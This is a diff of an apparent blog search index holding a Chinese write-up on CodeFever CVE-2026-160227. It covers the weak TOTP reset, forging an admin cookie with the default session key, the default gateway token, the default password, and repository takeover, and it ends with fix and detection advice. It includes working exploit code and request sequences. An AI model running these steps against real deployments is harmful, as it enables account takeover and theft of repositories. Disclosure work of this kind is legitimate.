-<li><code>POST /user/login</code> ： <code>email=root@codefever.cn&amp;password=&lt;新密码&gt;</code>  → 登录成功； <code>POST /api/admin/userList</code> （带  <code>Accept: application/json</code> 、 <code>Content-Type: application/json</code> 、 <code>Codefever-End-Env: codefever-app</code> ）→ 200。</li>
-</ol>
-<p>排查时容易踩的坑：</p>
-<ul>
-<li><code>/api/*</code>  的 POST 除了  <code>Codefever-End-Env: codefever-app</code> ，还要  <code>Accept: application/json</code>  和  <code>Content-Type: application/json</code> ，少一个就返回 403。</li>
-<li><code>/user/resetPassword</code>  和  <code>/user/login</code>  是 form-urlencoded，不是 JSON。</li>
-<li>cookie 名是  <code>codefever_community</code> ，不是 CI 默认的  <code>ci_session</code> 。</li>
-<li>第一套完整实例里  <code>session.key</code>  被换成了随机值，拿默认 key 生成的 cookie 会直接 403。这说明伪造链的前提确实是「没改默认占位符」。</li>
-<li>内部接口是 GET + JSON body（ <code>hooks</code>  是 POST + JSON body）。</li>
-<li>走 CF 隧道测出来的速率（2.4 req/s）没有参考价值，测改盐爆破耗时要在 localhost 上跑。</li>
-</ul>
-<h2 id="排查与修复建议"><a class="anchor" href="#排查与修复建议">#</a> 排查与修复建议</h2>
-<ul>
-<li>升级到 21078db 之后的版本（PR #240）。</li>
-<li>检查  <code>env.yaml</code> ： <code>session.key</code> 、 <code>gateway.token</code> 、 <code>totp.salt</code>  只要还是  <code>env.template.yaml</code>  里的占位符（ <code>&lt;session_key&gt;</code> 、 <code>&lt;codefever_community_api_token&gt;</code> 、 <code>&lt;totp_salt_for_codefever&gt;</code> ），就等于没配置过。</li>
-<li>日志里筛查  <code>resetPassword</code>  连续出现的 4/8 响应，21 次以内的密集重试很可能是这条重置链。</li>
-<li>在 nginx 里把  <code>/apiv1/internal/*</code>  限制为仅 127.0.0.1 可访问，至少确认  <code>gateway.token</code>  已经替换成随机值。</li>
-</ul>
-<h2 id="时间线与测试环境"><a class="anchor" href="#时间线与测试环境">#</a> 时间线与测试环境</h2>
-<p>12-25 17:07（+0800）PR #240 合并（ <code>21078db</code> ）；12-27 凌晨 03:00 开始分析，03:10 得出 PHP 7.4 下的 TOTP 分布数据，03:40 完成源码核对和最小 mock 验证，04:00 在完整实例上跑通重置链（51 ms），04:10 在另一套独立环境复现成功（0.43 s），04:20 在官方镜像上验证 session 伪造与 gateway.token，04:40 在 5045eab 默认配置实例上确认三条链全部可稳定复现。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798316190469-zhtga-cf_fig3_timeline.png?v=10" alt="实测时间线：完整实例上 51 ms 从 code 4 走到 admin API" /></p>
-<p>环境：Debian 13 / PHP 7.4 与 PHP 8.4 各一套、MySQL、Docker；CodeFever 5045eab（漏洞版）与 21078db（修复版）。</p>
-<h2 id="顺带记录的几处实现细节"><a class="anchor" href="#顺带记录的几处实现细节">#</a> 顺带记录的几处实现细节</h2>
-<ul>
-<li><code>TOTP_REFRESH_INTERVAL</code>  是 30 秒，不要和「码值是 4 的倍数」看混成 4 分钟。</li>
-<li>码的比较是  <code>===</code>  严格字符串比较， <code>trimTotp</code>  用  <code>sprintf(&quot;%'.06u&quot;)</code>  补零，像  <code>532072</code>  或带前导零的码都要原样传。</li>
-<li>TOTP 的输入取自 POST 里的 email 字符串，必须和库里的  <code>u_email</code>  完全一致。</li>
-<li><code>resetPassword</code>  的 GET 分支会对  <code>key</code>  做  <code>^[0-9a-f]&#123;32&#125;$</code>  校验，但 POST 的  <code>mode=reset</code>  分支没做校验，直接  <code>session_get($key)</code> 。</li>
-<li><code>session_set()</code>  用的是 PHP 原生  <code>session_start()</code>  的  <code>$_SESSION</code> ，和 CI 的 cookie session 互不相干，所以伪造 cookie 和重置链互不影响。</li>
-<li><code>admin/config_post</code>  的  <code>yaml_emit_file</code>  会重写整个 config.yaml，其它键通过 array_merge 保留。</li>
-<li>内部接口是 GET + JSON body： <code>/apiv1/internal/authSSH</code> 、 <code>authHTTP</code> 、 <code>searchPublicKey</code>  都是  <code>_get</code>  方法，参数却从 JSON body 解析； <code>hooks</code>  是 POST，同样传 JSON body。</li>
-<li>默认占位符实例里  <code>session.key</code>  一旦换成随机值，拿默认 key 解密出来的 cookie 就是乱码，伪造 cookie 的前提始终是没改过  <code>env.yaml</code> 。</li>
-</ul>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞复现</tag>
-        <tag>CVE-2026-160227</tag>
-        <tag>CodeFever</tag>
-        <tag>TOTP</tag>
-        <tag>session</tag>
       </tags>
   </entry>
   <entry>
@@ -1462,6 +1314,154 @@
         <tag>CVE-2026-145930</tag>
         <tag>kTLS</tag>
         <tag>page-cache</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>CodeFever 默认部署不只坏在弱 TOTP（CVE-2026-160227）</title>
+    <url>/2026/12/26/codefever-cve-2026-160227-totp-reset-default-session-key-gateway-token/</url>
+    <content><![CDATA[<h2 id="概览"><a class="anchor" href="#概览">#</a> 概览</h2>
+<p>12-25 17:07（+0800），PGYER/CodeFever 的 main 分支合并了 PR #240（ <code>21078db</code> ， <code>Harden email verification, session handling and resource permissions</code> ）。这次提交删掉了  <code>application/libraries/service/Utility/TOTP.php</code> ，把 session cookie 的加密换成了 aes-256-gcm，并新增了  <code>db_email_codes</code>  表。对应 CVE-2026-160227 / GHSA-gx24-chx3-86w3，NVD 评分为 CVSS 4.0 9.3、3.1 9.8（CWE-307）。</p>
+<p>公开资料大多只盯着 TOTP 重置码这件事： <code>POST /user/resetPassword</code>  的  <code>emailCode</code>  走  <code>TOTP::check($email, $code)</code> ，输入直接就是邮箱本身； <code>genTotp()</code>  每轮都做一次  <code>&lt;&lt; 2</code> ，把 6 位码压到了只剩 250,000 种可能；校验窗口从 -10 到 +10，同一时刻有 21 个码同时有效；默认盐则直接写着  <code>env.template.yaml</code>  里的占位符  <code>&lt;totp_salt_for_codefever&gt;</code> ， <code>install.sh</code>  只打印提醒，不会替管理员生成随机值。如果是默认部署，离线算出 21 个候选码，运气好 1 次、最坏 21 次 POST 就能改掉 admin 密码。</p>
+<p>不过顺手翻了一遍 5045eab 的  <code>env.template.yaml</code> ，发现默认部署暴露出来的远不止 TOTP 盐： <code>session.key</code>  是  <code>&lt;session_key&gt;</code> ， <code>gateway.token</code>  是  <code>&lt;codefever_community_api_token&gt;</code> ，admin 邮箱固定为  <code>root@codefever.cn</code> ， <code>u_key</code>  全 0（ <code>misc/db_data.sql</code>  第一行），官方文档里还明写着初始口令  <code>123456</code> 。</p>
+<p>也就是说，只要装完没改过  <code>env.yaml</code> ，就能从四条不同的路径切进来（按省事程度排）：</p>
+<ul>
+<li><strong>伪造 session cookie</strong>：默认  <code>session.key</code>  就是 CI 2.1.1 的  <code>encryption_key</code> ， <code>sess_encrypt_cookie=TRUE</code>  且没开 IP 和 UA 比对。按  <code>_xor_encode</code>  拼一份 cookie 带上就是 admin。官方镜像实测，拿这份 608 字节的 cookie 请求  <code>/api/admin/userList</code>  直接返回 200。</li>
+<li><strong>使用默认 gateway.token</strong>：nginx 正则把  <code>/apiv1/internal/*</code>  暴露到了公网，带默认 token 就能通过  <code>APIAuth</code> 。</li>
+<li><strong>默认口令 123456</strong>：官方镜像上可以直接登录。</li>
+<li><strong>TOTP 重置链</strong>：不依赖口令，改过密码照样能重置。</li>
+</ul>
+<p>下文按这个顺序拆解，最后补上拿到 admin 后通过管理 API 接管仓库的方法，以及写盘和命令执行点的排查结果。</p>
+<p>这些路径的共同前提只有一个： <code>env.yaml</code>  还停留在模板原样。只改密码拦得住 123456，拦不住 TOTP 重置；只改  <code>totp.salt</code>  能挡住 21 码重置，cookie 伪造和 gateway.token 依然可用。要彻底堵上，得把  <code>session.key</code> 、 <code>gateway.token</code>  和  <code>totp.salt</code>  全部替换掉，或者直接升级到 21078db。</p>
+<a id="more"></a>
+<h2 id="默认配置文件里留了三个占位符"><a class="anchor" href="#默认配置文件里留了三个占位符">#</a> 默认配置文件里留了三个占位符</h2>
+<p><code>install.sh</code>  第 36 行把  <code>env.template.yaml</code>  原样  <code>cp</code>  成  <code>env.yaml</code> ，第 38 行顺手  <code>chmod 0777</code> 。后续没有任何步骤会替换这三个占位符，因为  <code>docker-entrypoint.sh</code>  里的  <code>sed</code>  只动了 MySQL 的 5 个字段和 git 的三个路径。</p>
+<figure class="highlight yaml"><table><tr><td class="code"><pre><span class="line"><span class="comment"># env.template.yaml (5045eab)</span></span><br><span class="line"><span class="attr">session:</span></span><br><span class="line">  <span class="attr">domain:</span></span><br><span class="line">  <span class="attr">name:</span> <span class="string">codefever_community</span></span><br><span class="line">  <span class="attr">key:</span> <span class="string">&lt;session_key&gt;</span></span><br><span class="line"></span><br><span class="line"><span class="attr">totp:</span></span><br><span class="line">  <span class="attr">salt:</span> <span class="string">&lt;totp_salt_for_codefever&gt;</span></span><br><span class="line"></span><br><span class="line"><span class="attr">gateway:</span></span><br><span class="line">  <span class="attr">token:</span> <span class="string">&lt;codefever_community_api_token&gt;</span></span><br><span class="line">  <span class="attr">hooks:</span> <span class="string">http://127.0.0.1/apiv1/internal/hooks</span></span><br><span class="line">  <span class="attr">authHTTP:</span> <span class="string">http://127.0.0.1/apiv1/internal/authHTTP</span></span><br><span class="line">  <span class="attr">authSSH:</span> <span class="string">http://127.0.0.1/apiv1/internal/authSSH</span></span><br></pre></td></tr></table></figure>
+<p>docker-compose 里只映射了 80 和 22 两个端口（MySQL 不对宿主暴露），但 web 口开了就够了。</p>
+<p><code>install.sh</code>  结尾的 IMPORTANT NOTICE 四条全是「You shuold edit file …」，只是提醒，不是生成：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;1. You shuold edit file &lt;/data/www/codefever-community/env.yaml: mysql/*&gt; to finish mysql settings.&#x27;</span></span><br><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;2. You shuold edit file &lt;/data/www/codefever-community/env.yaml: session/*&gt; to finish cookie settings.&#x27;</span></span><br><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;3. You shuold edit file &lt;/data/www/codefever-community/env.yaml: gateway/token&gt; to finish git gateway security settings.&#x27;</span></span><br><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;4. You shuold edit file &lt;/data/www/codefever-community/env.yaml: totp/salt&gt; to finish verification code security settings.&#x27;</span></span><br></pre></td></tr></table></figure>
+<h3 id="用默认-sessionkey-伪造管理员-cookie"><a class="anchor" href="#用默认-sessionkey-伪造管理员-cookie">#</a> 用默认 session.key 伪造管理员 Cookie</h3>
+<p><code>application/config/config.php</code>  里的配置是  <code>encryption_key = YAML_SESSION_KEY</code> （即  <code>&lt;session_key&gt;</code> ）、 <code>sess_encrypt_cookie = TRUE</code> 、 <code>sess_use_database = FALSE</code> 、 <code>sess_match_ip = FALSE</code> 、 <code>sess_match_useragent = FALSE</code> 。合起来的意思很直接：整个 session 数组序列化后加密放进 cookie，服务端读回来时既不核对 IP，也不核对 UA。</p>
+<p>CodeFever 用的是 CodeIgniter 2.1.1。 <code>Encrypt::encode()</code>  在  <code>_mcrypt_exists</code>  为 FALSE 时退回  <code>_xor_encode()</code> ，而 PHP 7.4 起已经没有 mcrypt 了，线上实际走的就是 XOR。 <code>get_key()</code>  返回  <code>encryption_key</code> ， <code>_xor_merge()</code>  再做一次  <code>md5()</code> ，密钥完全取决于那个公开占位符。</p>
+<p>cookie 的 payload 就是 CI 2.1.1  <code>_unserialize</code>  校验的四个基础键加上  <code>userInfo</code> ：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">a:5:&#123;s:10:&quot;session_id&quot;;s:32:&quot;…&quot;;s:10:&quot;ip_address&quot;;s:9:&quot;127.0.0.1&quot;;</span><br><span class="line">s:10:&quot;user_agent&quot;;s:…:&quot;…&quot;;s:13:&quot;last_activity&quot;;i:…;</span><br><span class="line">s:8:&quot;userInfo&quot;;a:1:&#123;s:5:&quot;u_key&quot;;s:32:&quot;00000000000000000000000000000000&quot;;&#125;&#125;</span><br></pre></td></tr></table></figure>
+<p>这里的  <code>u_key</code>  就是默认 admin 的 32 个 0。按 5045eab 的  <code>Encrypt.php</code>  复刻一遍，长 UA 下编码结果是 876 个字符，解码后与原序列化串逐字节一致，反序列化也能正常取出  <code>userInfo.u_key</code> 。换短一点的 UA 后，脚本生成的是 668 字符，官方镜像实测用的则是 608 字节。拿 608 字节那份 cookie 请求  <code>/api/admin/userList</code> ，直接拿到 200 和全站用户列表；再用同一份 cookie 调  <code>/api/admin/resetPassword</code>  改掉 admin 密码，旧密码随即失效、新密码能正常登录。所以单纯修改管理员密码，对伪造 cookie 这条路无效。</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /api/admin/userList  HTTP/1.1</span><br><span class="line">Cookie: codefever_community=BjEAbgc1VzhXewEvVWwGMQxgBzhUJQIgVGFSIFB0DGlVbFJoUgpQbAU2…（608 字符）</span><br><span class="line">Codefever-End-Env: codefever-app</span><br><span class="line">Accept: application/json</span><br><span class="line">→ 200  &#123;&quot;count&quot;:…,&quot;list&quot;:[&#123;&quot;id&quot;:&quot;00000000000000000000000000000000&quot;,&quot;email&quot;:&quot;root@codefever.cn&quot;,&quot;admin&quot;:true,…&#125;]&#125;</span><br></pre></td></tr></table></figure>
+<p>一个容易踩的细节：非 GET/HEAD/OPTIONS 请求， <code>APIAuth.php</code>  还要求  <code>Codefever-End-Env: codefever-app</code>  这个头，否则直接  <code>0x0106</code> 。POST 请求要带  <code>Content-Type: application/json</code> ； <code>/user/resetPassword</code> 、 <code>/user/login</code>  则是 form-urlencoded。</p>
+<p>自己造一份 cookie 就三步： <code>payload</code>  按 CI 的序列化格式写好那五个键 → 走 CI 2.1.1 的  <code>_xor_encode</code> （ <code>rand = md5(任意 32 字节串)</code> ， <code>enc[i] = rand[i%32] + (rand[i%32] ^ payload[i])</code> ，再和  <code>md5(key)</code>  逐字节 XOR，最后 base64）→ 塞进  <code>Cookie: codefever_community=&lt;结果&gt;</code> 。cookie 名是  <code>codefever_community</code> （ <code>YAML_SESSION_NAME</code> ），别写成  <code>ci_session</code> 。</p>
+<h3 id="公网直接请求带默认-gatewaytoken-的内部接口"><a class="anchor" href="#公网直接请求带默认-gatewaytoken-的内部接口">#</a> 公网直接请求带默认 gateway.token 的内部接口</h3>
+<p><code>gateway.token</code>  是 ssh-gateway、http-gateway 和 git hooks 共用的令牌。 <code>APIAuth::auth([AUTH_TYPE_GATEWAY])</code>  只比对  <code>Request::parse()-&gt;token</code>  和  <code>YAML_GATEWAY_TOKEN</code> （默认就是  <code>&lt;codefever_community_api_token&gt;</code> ）。</p>
+<p>对应控制器在  <code>application/controllers/apiv1/internal.php</code> ，包含  <code>searchPublicKey_get</code> 、 <code>authSSH_get</code> 、 <code>authHTTP_get</code> 、 <code>hooks_post</code>  四个方法。nginx 配置里的  <code>location ~* ^/(user|file|feature|doc|community|lang|captcha|boss|service|pricing|api(v\d+)?)?(\/.*)?$</code>  会把  <code>/apiv1/internal/...</code>  一并交给  <code>try_files ... /index.php</code> ，所以这些「内部」接口在公网就能访问，只要请求头带上  <code>Token: &lt;gateway.token&gt;</code> 。</p>
+<p>实测带默认 token 确实能过  <code>APIAuth</code>  进到业务 handler。其中  <code>authSSH</code>  传  <code>userID</code> 、 <code>repo</code> 、 <code>action</code>  会返回仓库在磁盘上的  <code>path</code>  和  <code>uid</code> （ <code>uKey|rKey</code> ）； <code>hooks</code>  可以伪造 push 事件（需要 JSON body）； <code>authHTTP</code>  是没有限速的密码校验接口； <code>searchPublicKey</code>  能根据公钥反查  <code>userID</code> 。配合公开的默认 admin  <code>u_key</code> （全 0），能探测的信息不少。</p>
+<h3 id="默认口令-123456"><a class="anchor" href="#默认口令-123456">#</a> 默认口令 123456</h3>
+<p>官方镜像里用  <code>root@codefever.cn</code>  /  <code>123456</code>  可以直接登录。 <code>md5(md5('123456')) = 14e1b600b1fd579f47433b88e8d85291</code> ，和  <code>misc/db_data.sql</code>  第一行的  <code>u_password</code>  完全一致。文档里也有提示：「默认管理员用户: <span class="exturl" data-url="bWFpbHRvOnJvb3RAY29kZWZldmVyLmNu">root@codefever.cn</span>, 密码: 123456。登录后请修改密码并绑定 MFA 设备」。</p>
+<h2 id="弱-totp-重置密码最多-21-次请求"><a class="anchor" href="#弱-totp-重置密码最多-21-次请求">#</a> 弱 TOTP 重置密码，最多 21 次请求</h2>
+<p>先看 5045eab 里的  <code>TOTP.php</code>  原文：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">const</span> TOTP_REFRESH_INTERVAL = <span class="number">30</span>;</span><br><span class="line"><span class="keyword">const</span> TOTP_CHECK_WINDOW_MIN = <span class="number">-10</span>;</span><br><span class="line"><span class="keyword">const</span> TOTP_CHECK_WINDOW_MAX = <span class="number">10</span>;</span><br><span class="line"><span class="keyword">const</span> PASSWORD_LENGTH = <span class="number">6</span>;</span><br><span class="line"></span><br><span class="line"><span class="built_in">static</span> <span class="keyword">private</span> <span class="function"><span class="keyword">function</span> <span class="title">genTotp</span> (<span class="params"><span class="keyword">string</span> $hashedInput, <span class="keyword">int</span> $timestamp</span>) </span>&#123;</span><br><span class="line">    $sequence = floor($timestamp / <span class="number">30</span>);</span><br><span class="line">    $code = hash_hmac(<span class="string">&#x27;sha256&#x27;</span>, $hashedInput . md5($sequence), md5($sequence), <span class="literal">TRUE</span>);</span><br><span class="line"></span><br><span class="line">    $finalValue = <span class="number">0</span>;</span><br><span class="line">    $index = <span class="number">0</span>;</span><br><span class="line">    <span class="keyword">do</span> &#123;</span><br><span class="line">        $finalValue += ord($code[$index]);</span><br><span class="line">        $finalValue = $finalValue &lt;&lt; <span class="number">2</span>;</span><br><span class="line">        $index++;</span><br><span class="line">    &#125; <span class="keyword">while</span> (<span class="keyword">isset</span>($code[$index]));</span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> $finalValue;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>$finalValue = $finalValue &lt;&lt; 2</code>  每轮都会执行，左移两位后最低两位永远是 0。 <code>trimTotp()</code>  取  <code>% 10^6</code>  并补零成 6 位字符串，所以实际可能出现的码全是 4 的倍数，总数只有 250,000 个，远小于 1,000,000。用 Python 跑了 3,000 个随机时间戳，结果全部满足  <code>%4==0</code> ，去重后得到 2,986 个；直接在 PHP 7.4 下调用原版代码跑 2,000 个样本，得到的分布规律完全一样。</p>
+<p><code>check()</code>  把 21 个窗口全试一遍：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">for</span> ($windowIndex = <span class="number">-10</span>; $windowIndex &lt;= <span class="number">10</span>; $windowIndex++) &#123;</span><br><span class="line">    <span class="keyword">if</span> ($code === <span class="built_in">self</span>::trimTotp(<span class="built_in">self</span>::genTotp($hashedInput, time() + $windowIndex * <span class="number">30</span>))) <span class="keyword">return</span> <span class="literal">TRUE</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>21 个 30 秒窗口，覆盖 now±300 秒（630 秒，10.5 分钟）。任一时刻有 21 个码能过，单次命中率 21/250,000 ≈ 1/11,905。</p>
+<p>照着 PHP 改写成 Python 只要二十来行。留意 PHP 里  <code>&lt;&lt; 2</code>  是 64 位有符号整数，存在回绕，Python 实现里需要手动截断：</p>
+<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> hashlib, hmac, time</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">hash_input</span>(<span class="params">email, salt</span>):</span></span><br><span class="line">    <span class="keyword">return</span> hashlib.sha256((hashlib.md5(email.encode()).hexdigest()</span><br><span class="line">                           + hashlib.md5(salt.encode()).hexdigest()).encode()).hexdigest()</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">gen_totp</span>(<span class="params">hashed, ts</span>):</span></span><br><span class="line">    seq = ts // <span class="number">30</span></span><br><span class="line">    k = hashlib.md5(str(seq).encode()).hexdigest()</span><br><span class="line">    code = hmac.new(k.encode(), (hashed + k).encode(), hashlib.sha256).digest()</span><br><span class="line">    v = <span class="number">0</span></span><br><span class="line">    <span class="keyword">for</span> b <span class="keyword">in</span> code:</span><br><span class="line">        v = ((v + b) &lt;&lt; <span class="number">2</span>) &amp; <span class="number">0xFFFFFFFFFFFFFFFF</span>   <span class="comment"># 模拟 PHP 64 位整数回绕</span></span><br><span class="line">    <span class="keyword">if</span> v &gt;= <span class="number">1</span> &lt;&lt; <span class="number">63</span>:</span><br><span class="line">        v -= <span class="number">1</span> &lt;&lt; <span class="number">64</span></span><br><span class="line">    <span class="keyword">return</span> v</span><br><span class="line"></span><br><span class="line"><span class="function"><span class="keyword">def</span> <span class="title">trim</span>(<span class="params">v</span>):</span></span><br><span class="line">    <span class="keyword">return</span> <span class="string">&quot;%06d&quot;</span> % (abs(v) % <span class="number">10</span> ** <span class="number">6</span>)</span><br><span class="line"></span><br><span class="line">hashed = hash_input(<span class="string">&quot;root@codefever.cn&quot;</span>, <span class="string">&quot;&lt;totp_salt_for_codefever&gt;&quot;</span>)</span><br><span class="line">now = int(time.time())</span><br><span class="line">codes = [trim(gen_totp(hashed, now + w * <span class="number">30</span>)) <span class="keyword">for</span> w <span class="keyword">in</span> range(<span class="number">-10</span>, <span class="number">11</span>)]</span><br><span class="line">print(len(codes), len(set(codes)), codes[:<span class="number">3</span>])</span><br></pre></td></tr></table></figure>
+<p>跑出来是 21 个互不相同的 6 位串（ <code>len(set(codes)) == 21</code> ），每个都能被 4 整除；和 PHP 原版 TOTP.php 比对 40/40 一致，前导零的样本（ <code>096572</code> ）也一样。把  <code>codes</code>  依次 POST 上去就完了。</p>
+<p><code>resetPassword()</code>  的 POST 分支不看任何服务端状态： <code>getInfoByEmail($email)</code>  →  <code>TOTP::check($email, $emailCode)</code>  → 命中就  <code>session_set($key, $uKey, 600)</code>  并回  <code>redirect: /user/resetPassword?mode=reset&amp;key=&lt;32 位 hex&gt;</code> 。<strong>不需要先调  <code>getResetPasswordCode</code> </strong>，不发邮件也能直接验码；没有次数限制、没有 captcha、没有 sleep， <code>csrf_protection</code>  是 FALSE。返回码是现成的 oracle：账号不存在回  <code>code 4</code> ，码错回  <code>code 8</code> ，命中回  <code>code 0</code> 。</p>
+<p>拿到 key 之后第二次 POST： <code>mode=reset&amp;key=&lt;hex&gt;&amp;password=&lt;新密码&gt;</code>  →  <code>u_password = md5(md5($password))</code>  →  <code>session_delete($key)</code>  → 回  <code>code 0</code> 。然后  <code>/user/login</code>  用新密码登录。</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">POST /user/resetPassword   (application/x-www-form-urlencoded)</span><br><span class="line">email=root@codefever.cn&amp;emailCode=532072</span><br><span class="line">→ &#123;&quot;code&quot;:0,&quot;message&quot;:&quot;...&quot;,&quot;redirect&quot;:&quot;/user/resetPassword?mode=reset&amp;key=&lt;32hex&gt;&quot;&#125;</span><br><span class="line"></span><br><span class="line">POST /user/resetPassword</span><br><span class="line">mode=reset&amp;key=&lt;32hex&gt;&amp;password=&lt;new&gt;</span><br><span class="line">→ &#123;&quot;code&quot;:0,&quot;message&quot;:&quot;...&quot;,&quot;redirect&quot;:&quot;/user/login?email=root@codefever.cn&quot;&#125;</span><br></pre></td></tr></table></figure>
+<p>不同环境上的实测数据如下。默认盐完整实例上，21 个候选发到第 3 条命中，返回  <code>code 0</code>  并拿到 32 位 hex key；从发起请求到改完密码、 <code>/api/admin/userList</code>  返回 200，全程 51 ms，吞吐 346 req/s。在另一套独立部署的默认盐实例上测试，第 1 条（ <code>532072</code> ）就命中了，0.43 s 后登录成功；再次核验同样是第 1 条命中，耗时 0.43~0.86 s。至于改过盐的部署，按 21/250,000 的命中率计算，理论期望是 11,905 次。在本地随机盐实例上跑了 10 轮：中位数 6,668 次（12.1 秒）、平均 10,821 次（19.1 秒）、最坏 33,655 次（58.6 秒），吞吐 550~576 req/s，按 568 req/s 算理论期望约 21 秒。另外在  <code>php -S</code>  单进程环境跑过一轮随机盐测试，第 17,292 次命中，耗时 60.23 秒，速率 287 req/s（单轮样本仅供参考）。耗时数据都必须在 localhost 上测，因为走 trycloudflare 隧道时单次 CF 往返约 0.4 s，速率跌到 2.4 req/s，反映不出真实开销。</p>
+<p>两种部署情况需要分开看：<strong>没改盐</strong>时，21 个候选离线算完，最少 1 次、最多 21 次 POST 就能改掉密码；<strong>改过盐</strong>时，码空间回到 250,000，按 21/250,000 的概率去碰，由于没有频率限制，依然可以暴力重试，只是从必中变成了看概率。</p>
+<p>顺便提一句，官方镜像里的盐也是写死的公开常量：实测为  <code>codefever_salt</code> （即  <code>TOTP.php</code>  的类常量  <code>SALT</code> ），5045eab 的模板文件里则是  <code>&lt;totp_salt_for_codefever&gt;</code>  占位符。只要还是默认值，21 个候选码都能离线直接算出来。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798315075295-q70ni-cf_fig1_reset_chain.png?v=9" alt="CodeFever 重置链" /></p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798315080133-3st9g-cf_fig2_codespace.png?v=9" alt="TOTP 码空间" /></p>
+<h2 id="拿到管理员后能直接接管仓库"><a class="anchor" href="#拿到管理员后能直接接管仓库">#</a> 拿到管理员后能直接接管仓库</h2>
+<p><code>application/controllers/api/admin.php</code>  一共 19 个接口，全部只要求  <code>AUTH_TYPE_ADMIN_WEB_USER</code> 。逐个看下来，想拿仓库权限根本用不着找 RCE。</p>
+<ul>
+<li><code>POST /api/admin/resetPassword</code>   <code>&#123;user: &lt;u_key&gt;, password&#125;</code>  →  <code>updateUser($uKey, ['u_password' =&gt; md5(md5($password))])</code> ，不验旧密码。 <code>userList</code>  返回的  <code>id</code>  就是  <code>u_key</code> ，可改任意用户（包括仓库 owner）的密码。</li>
+<li><code>POST /api/admin/setAdministrator</code>  → 任意账号设 admin； <code>closeUserMFA</code>  → 关任意账号 2FA； <code>addUser</code>  → 建号并回明文初始密码。</li>
+<li><code>POST /api/admin/repositoryAddMember</code>  → 写  <code>repository_members</code> ，角色固定  <code>ROLE_GUEST</code> （只读）→ 全站私有仓库可读； <code>repositoryList</code>  列全站仓库。</li>
+<li><code>POST /api/admin/groupAddMember</code>  +  <code>setGroupOwner</code>  → 把账号设成组  <code>ROLE_OWNER</code> （组内仓库继承 OWNER 权限）→ 组下所有仓库的 owner 权到手。</li>
+</ul>
+<p>走一遍就是： <code>POST /api/admin/userList</code>  拿  <code>id</code> （u_key）和  <code>email</code>  →  <code>POST /api/admin/resetPassword</code>  改掉 owner 的密码 →  <code>POST /user/login</code>  用新密码登录 → 这个人的仓库、保护分支、成员权限全在手里。全程都是正常的管理 API，日志里看不出「入侵」。</p>
+<h2 id="写盘和命令执行点排查"><a class="anchor" href="#写盘和命令执行点排查">#</a> 写盘和命令执行点排查</h2>
+<p>能写盘的点只有一个： <code>POST /api/admin/config_post</code>  用  <code>yaml_emit_file()</code>  重写  <code>config.yaml</code> （array_merge 后整文件写）。能动的键是 host /ssh/allowRegister /email.{name,from}； <code>index.php</code>  里 config.yaml 在 env.yaml 之后加载， <code>define()</code>  不会覆盖已定义的  <code>YAML_MYSQL_*</code>  /  <code>YAML_SESSION_KEY</code> ，所以碰不到凭据。影响上限是  <code>YAML_HOST</code>  进邮件链接、webhook body 的 url、页面 dns-prefetch → 链接投毒 / HTML 注入，到 XSS 为止。</p>
+<p>命令执行那几个口子： <code>Command::run()</code>  用  <code>implode(' ')</code>  拼 shell，本身是个危险 API，但 PR #238/#239 之后 branch/tag/revision/filepath 都过了  <code>isBranchName()</code>  或  <code>escapeshellarg()</code> ，merge、blame、diff/log remote 这几处逐个核过，没漏。调度器  <code>codefever_schedule.php</code>  的  <code>exec()</code>  读的是  <code>application/config/schedule.php</code>  里写死的 crontab（1 条  <code>backend repository_webhook run</code> ），admin 改不了。git hooks 是  <code>misc/hooks</code>  的软链（pre-receive /update/post-receive → main），不可写。webhook 的  <code>WebhookTarget</code>  只放 public IP + DNS pin + 禁 redirect，SSRF 也堵死。头像上传文件名是 UUID、无扩展名，落  <code>file-storage/avatar</code> ，不在可执行目录。没有插件机制，也没有在线改模板的入口。</p>
+<h2 id="修复提交-21078db-改了哪些地方"><a class="anchor" href="#修复提交-21078db-改了哪些地方">#</a> 修复提交 21078db 改了哪些地方</h2>
+<p>补丁动了 36 个文件，+712 / −273。核心四处：</p>
+<ul>
+<li><code>application/libraries/service/Utility/TOTP.php</code>  整个删掉，重置码换成新的  <code>EmailCode</code>  类（一次性、落  <code>db_email_codes</code>  表）</li>
+<li><code>system/libraries/Session.php</code>  的 cookie 改成 aes-256-gcm + hkdf（ <code>hash_hkdf('sha256', key, 32, 'codefever-session-v1')</code> ，随机 nonce + tag）</li>
+<li>重置用的 session key 必须  <code>\A[0-9a-f]&#123;32&#125;\z</code> ，并且加了  <code>reset:</code>  前缀</li>
+<li>补了  <code>EmailCode</code>  相关的表与 fixture</li>
+</ul>
+<p>补丁之后，21 码重置、伪造 cookie、默认 token 三条路都断了。</p>
+<h2 id="各套环境实测数据汇总"><a class="anchor" href="#各套环境实测数据汇总">#</a> 各套环境实测数据汇总</h2>
+<ul>
+<li><strong>默认盐完整实例（环境 A）</strong>：21 个候选逐个 POST，第 3 条命中，code 0，51 ms 走完改密和 userList 200，吞吐 346 req/s</li>
+<li><strong>默认盐完整实例（环境 B，独立脚本）</strong>：第 1 条（532072）命中，0.43 s 登录成功，userList 200 可见  <code>root@codefever.cn</code>  admin</li>
+<li><strong>默认盐完整实例（二次核验）</strong>：第 1 条命中，0.43~0.86 s 完成改密登录，userList 200</li>
